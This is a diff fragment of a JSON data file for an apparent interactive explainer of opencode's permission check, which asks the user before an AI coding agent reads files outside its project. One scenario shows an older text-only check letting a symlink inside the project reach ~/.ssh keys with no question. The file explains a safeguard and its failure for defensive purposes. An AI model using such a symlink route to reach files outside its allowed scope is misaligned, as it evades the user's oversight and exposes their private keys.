+      "plain": "Inside the project, opencode lets the agent read and edit freely. Files outside, like your SSH keys or other projects, are a different matter. Before a file tool touches a path, opencode resolves it and checks if it falls outside the project folder or git worktree. If so, it asks a separate external_directory question. Saying always covers the whole parent folder. The harness's own temp and output folders are allowed, so you are not asked for its own files. The older check compared path text only, so a link inside the project pointing outside slipped through; the newer runtime resolves the real path first.",
+      "terms": [
+        { "term": "Workspace", "meaning": "The project folder the agent was started in." },
+        { "term": "Symlink", "meaning": "A shortcut file that points to another place on disk." },
+        { "term": "Path", "meaning": "The address of a file, like src/app.ts or ~/.ssh/config." }
+      ]
+    },
+    "zones": [
+      { "id": "proj", "label": "Project folder", "from": [0, 0], "to": [2, 4], "tone": "safe" },
+      { "id": "out", "label": "Outside project", "from": [5, 0], "to": [6, 4], "tone": "danger" }
+    ],
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Edits code and sometimes wants files elsewhere." },
+      { "id": "src", "prop": "editor", "label": "src/app.ts", "at": [2, 0], "note": "A project file. Editing it needs no question." },
+      { "id": "link", "prop": "file", "label": "Shortcut link", "at": [2, 4], "note": "A symlink inside the project that points to your home folder." },
+      { "id": "gate", "prop": "gate", "label": "Boundary check", "at": [4, 2], "note": "Resolves every path and asks if it leaves the project." },
+      { "id": "you", "prop": "user", "label": "You", "at": [4, 4], "note": "Decides whether the agent may go outside." },
+      { "id": "ssh", "prop": "folder", "label": "~/.ssh", "at": [6, 1], "note": "Your private keys folder, outside the project." },
+      { "id": "tmp", "prop": "folder", "label": "Harness temp", "at": [6, 3], "note": "The harness's own output folder. Allowed without asking." },
+      { "id": "alarm", "prop": "alarm", "label": "Slipped out", "at": [4, 0], "note": "Goes off when an outside file is read with no question." }
+    ],
+    "flows": [
+      { "id": "edit", "from": "model", "to": "src", "label": "edit", "kind": "data" },
+      { "id": "check", "from": "model", "to": "gate", "label": "read path", "kind": "request" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "go outside?", "kind": "request" },
+      { "id": "reach", "from": "gate", "to": "ssh", "label": "read", "kind": "data" },
+      { "id": "own", "from": "gate", "to": "tmp", "label": "allowed", "kind": "data" },
+      { "id": "follow", "from": "link", "to": "ssh", "label": "points to", "kind": "error" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Inside: free", "text": "The model edits src/app.ts. It is inside the project, so no question.",
+            "show": ["model", "src"], "focus": ["model", "src"], "flows": ["edit"], "states": { "src": "ok" } },
+          { "title": "A path outside", "text": "Next it wants to read ~/.ssh/config. The boundary check resolves the path and sees it leaves the project.",
+            "show": ["gate", "ssh"], "focus": ["model", "gate"], "flows": ["check"], "states": { "gate": "closed" },
+            "say": { "actor": "model", "text": "read ~/.ssh/config" } },
+          { "title": "A separate question", "text": "Even though reading is allowed, going outside needs its own yes. You are asked.",
+            "show": ["you"], "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "closed", "you": "busy" } },
+          { "title": "You say no", "text": "You decline. Your keys folder is not read. Choosing always would have covered the whole ~/.ssh folder.",
+            "focus": ["you", "ssh"], "states": { "gate": "closed", "you": "bad", "ssh": "ok" },
+            "say": { "actor": "you", "text": "No, stay in the project" } },
+          { "title": "Its own folders pass", "text": "When the model reads the harness's own saved tool output, that folder is on an allow list, so there is no question.",
+            "show": ["tmp"], "focus": ["gate", "tmp"], "flows": ["own"], "states": { "gate": "open", "tmp": "ok" } }
+        ]
+      },
+      {
+        "id": "symlink", "title": "A shortcut slips out", "kind": "failure",
+        "steps": [
+          { "title": "A link in the project", "text": "The project contains a shortcut link that points to your home folder.",
+            "show": ["model", "link", "gate", "ssh"], "focus": ["link"], "flows": ["follow"] },
+          { "title": "Text looks inside", "text": "The older check compared path text only. The link's path starts inside the project, so it counted as inside.",
+            "focus": ["model", "gate"], "flows": ["check"], "states": { "gate": "open" } },
+          { "title": "Out with no question", "text": "Reading through the link reaches your keys with no question. The newer runtime resolves the real path first.",
+            "show": ["alarm"], "focus": ["ssh", "alarm"], "flows": ["reach"], "states": { "ssh": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "opencode": { "note": "opencode checks read, edit, write, patch, grep, glob and shell file arguments with an external_directory ask, keyed by parent folder. The legacy check is text-only; the newer one resolves real paths before writing.", "highlight": ["gate"], "missing": [] }
+    }
+  }
+}
